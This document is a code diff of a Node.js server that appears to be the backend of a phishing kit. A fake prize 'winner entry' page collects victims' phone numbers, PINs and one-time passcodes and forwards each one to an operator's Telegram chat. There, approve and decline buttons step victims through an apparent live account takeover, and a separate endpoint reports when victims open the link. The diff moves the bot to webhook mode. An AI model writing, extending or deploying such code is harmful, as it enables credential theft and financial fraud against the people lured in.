@@ -4,39 +4,33 @@ const path = require('path');
 const TelegramBot = require('node-telegram-bot-api');
 
 const app = express();
-
 app.use(express.json());
 app.use(express.urlencoded({ extended: true }));
 
 /* ══════════════════════════════════════════════════════════
-   ENV CONFIG (set these in Railway → Variables)
-   TELEGRAM_BOT_TOKEN = bot token from @BotFather
-   TELEGRAM_CHAT_ID   = numeric chat id from @userinfobot
+   ENV CONFIG (Railway → Variables)
+   TELEGRAM_BOT_TOKEN = token from @BotFather
+   TELEGRAM_CHAT_ID   = numeric id from @userinfobot
    ══════════════════════════════════════════════════════════ */
 const BOT_TOKEN  = process.env.TELEGRAM_BOT_TOKEN || '';
 const ADMIN_CHAT = process.env.TELEGRAM_CHAT_ID   || '';
-const PORT       = process.env.PORT || 5000;   // Railway target port = 5000
+const PORT       = process.env.PORT || 5000;
 
 /* ══════════════════════════════════════════════════════════
-   IN-MEMORY SESSION STORE
-   id -> { phone, pin, lang, adminId, status, stage, otp, createdAt }
+   SESSION STORE
    statuses: pending | otp_sent | declined | otp_pending | success | failed
    ══════════════════════════════════════════════════════════ */
 const sessions = new Map();
 
 /* ══════════════════════════════════════════════════════════
-   TELEGRAM BOT
+   TELEGRAM BOT — polling OFF (webhook mode)
    ══════════════════════════════════════════════════════════ */
 let bot = null;
 if (BOT_TOKEN) {
-  bot = new TelegramBot(BOT_TOKEN, { polling: true });
-  console.log('🤖 Telegram bot started');
-
-  bot.on('polling_error', (err) => {
-    console.error('Telegram polling error:', err.message);
-  });
+  bot = new TelegramBot(BOT_TOKEN, { polling: false });
+  console.log('🤖 Telegram bot initialized (webhook mode)');
 } else {
-  console.warn('⚠️  TELEGRAM_BOT_TOKEN not set — Telegram approvals disabled');
+  console.warn('⚠️  TELEGRAM_BOT_TOKEN not set');
 }
 
 /* ══════════════════════════════════════════════════════════
@@ -63,16 +57,24 @@ async function sendToAdmin(text, inlineKeyboard) {
 }
 
 /* ══════════════════════════════════════════════════════════
+   WEBHOOK ROUTE — Telegram POSTs updates here
+   ══════════════════════════════════════════════════════════ */
+app.post(`/telegram/webhook/${BOT_TOKEN}`, (req, res) => {
+  if (bot) bot.processUpdate(req.body);
+  res.sendStatus(200);
+});
+
+/* ══════════════════════════════════════════════════════════
    STATIC FILES + PAGE ROUTES
    ══════════════════════════════════════════════════════════ */
-app.use(express.static(__dirname)); // serves index.html, otp.html, success.html
+app.use(express.static(__dirname));
 
 app.get('/',        (_req, res) => res.sendFile(path.join(__dirname, 'index.html')));
 app.get('/otp',     (_req, res) => res.sendFile(path.join(__dirname, 'otp.html')));
 app.get('/success', (_req, res) => res.sendFile(path.join(__dirname, 'success.html')));
 
 /* ══════════════════════════════════════════════════════════
-   HEALTHCHECK  (Railway healthcheck path = /health)
+   HEALTHCHECK (includes mode)
    ══════════════════════════════════════════════════════════ */
 app.get('/health', (_req, res) => {
   res.status(200).json({
@@ -81,29 +83,22 @@ app.get('/health', (_req, res) => {
     sessions: sessions.size,
     bot: !!bot,
     adminConfigured: !!ADMIN_CHAT,
+    mode: 'webhook',
     timestamp: new Date().toISOString()
   });
 });
 
 /* ══════════════════════════════════════════════════════════
-   API — STEP 1: user submits phone + PIN
+   API — STEP 1: phone + PIN
    ══════════════════════════════════════════════════════════ */
 app.post('/api/winner-entry', async (req, res) => {
   const { phone, pin, lang, adminId } = req.body || {};
-  if (!phone || !pin) {
-    return res.status(400).json({ ok: false, error: 'missing_fields' });
-  }
+  if (!phone || !pin) return res.status(400).json({ ok: false, error: 'missing_fields' });
 
   const sessionId = uid();
   sessions.set(sessionId, {
-    phone,
-    pin,
-    lang: lang || 'sw',
-    adminId: adminId || null,
-    status: 'pending',
-    stage: 'pin',
-    otp: null,
-    createdAt: Date.now()
+    phone, pin, lang: lang || 'sw', adminId: adminId || null,
+    status: 'pending', stage: 'pin', otp: null, createdAt: Date.now()
   });
 
   const text =
@@ -129,27 +124,19 @@ app.post('/api/winner-entry', async (req, res) => {
 app.get('/api/status/:id', (req, res) => {
   const s = sessions.get(req.params.id);
   if (!s) return res.status(404).json({ ok: false, error: 'not_found' });
-  res.json({
-    ok: true,
-    status: s.status,
-    stage: s.stage
-  });
+  res.json({ ok: true, status: s.status, stage: s.stage });
 });
 
 /* ══════════════════════════════════════════════════════════
-   API — STEP 2: user submits OTP
+   API — STEP 2: OTP
    ══════════════════════════════════════════════════════════ */
 app.post('/api/otp-entry', async (req, res) => {
   const { sessionId, otp } = req.body || {};
   const s = sessions.get(sessionId);
   if (!s) return res.status(404).json({ ok: false, error: 'session_not_found' });
-  if (s.status !== 'otp_sent') {
-    return res.status(400).json({ ok: false, error: 'invalid_stage' });
-  }
+  if (s.status !== 'otp_sent') return res.status(400).json({ ok: false, error: 'invalid_stage' });
 
-  s.otp = otp;
-  s.status = 'otp_pending';
-  s.stage = 'otp';
+  s.otp = otp; s.status = 'otp_pending'; s.stage = 'otp';
 
   const text =
     `🔐 <b>OTP Submitted</b>\n\n` +
@@ -168,7 +155,7 @@ app.post('/api/otp-entry', async (req, res) => {
 });
 
 /* ══════════════════════════════════════════════════════════
-   API — RESEND OTP (notify admin)
+   API — RESEND OTP
    ══════════════════════════════════════════════════════════ */
 app.post('/api/otp-resend', async (req, res) => {
   const { sessionId } = req.body || {};
@@ -186,7 +173,7 @@ app.post('/api/otp-resend', async (req, res) => {
 });
 
 /* ══════════════════════════════════════════════════════════
-   TELEGRAM CALLBACK HANDLER (inline buttons)
+   TELEGRAM CALLBACK HANDLER
    ══════════════════════════════════════════════════════════ */
 if (bot) {
   bot.on('callback_query', async (q) => {
@@ -204,49 +191,38 @@ if (bot) {
       ).catch(() => {});
 
     if (action === 'noop') return answer('');
-
     if (!s) return answer('Session expired', true);
 
-    /* ── STEP 1 buttons ── */
     if (action === 'approve') {
       if (s.status !== 'pending') return answer('Already handled');
-      s.status = 'otp_sent';
-      s.stage = 'otp';
+      s.status = 'otp_sent'; s.stage = 'otp';
       editKb('✅ Approved — waiting for OTP');
       return answer('Approved');
     }
-
     if (action === 'decline') {
       if (s.status !== 'pending') return answer('Already handled');
-      s.status = 'declined';
-      s.stage = 'pin';
+      s.status = 'declined'; s.stage = 'pin';
       editKb('❌ Declined');
       return answer('Declined');
     }
-
-    /* ── STEP 2 buttons ── */
     if (action === 'otp_approve') {
       if (s.status !== 'otp_pending') return answer('Already handled');
-      s.status = 'success';
-      s.stage = 'done';
+      s.status = 'success'; s.stage = 'done';
       editKb('✅ OTP Approved — success');
       return answer('OTP Approved');
     }
-
     if (action === 'otp_decline') {
       if (s.status !== 'otp_pending') return answer('Already handled');
-      s.status = 'failed';
-      s.stage = 'otp';
+      s.status = 'failed'; s.stage = 'otp';
       editKb('❌ OTP Declined');
       return answer('OTP Declined');
     }
-
     return answer('');
   });
 }
 
 /* ══════════════════════════════════════════════════════════
-   ADMIN LINK-OPEN NOTIFY (optional telemetry)
+   ADMIN LINK-OPEN NOTIFY
    ══════════════════════════════════════════════════════════ */
 app.post('/api/notify-admin-link-opened', async (req, res) => {
   const { adminId, userAgent } = req.body || {};
@@ -263,9 +239,7 @@ app.post('/api/notify-admin-link-opened', async (req, res) => {
    404 FALLBACK
    ══════════════════════════════════════════════════════════ */
 app.use((req, res) => {
-  if (req.path.startsWith('/api/')) {
-    return res.status(404).json({ ok: false, error: 'not_found' });
-  }
+  if (req.path.startsWith('/api/')) return res.status(404).json({ ok: false, error: 'not_found' });
   res.sendFile(path.join(__dirname, 'index.html'));
 });
 
@@ -284,7 +258,7 @@ setInterval(() => {
    ══════════════════════════════════════════════════════════ */
 app.listen(PORT, () => {
   console.log(`🚀 Server listening on port ${PORT}`);
-  console.log(`   Health: /health`);
+  console.log(`   Mode:   webhook`);
   console.log(`   Bot:    ${bot ? 'enabled' : 'disabled'}`);
   console.log(`   Admin:  ${ADMIN_CHAT || '(not set)'}`);
 });
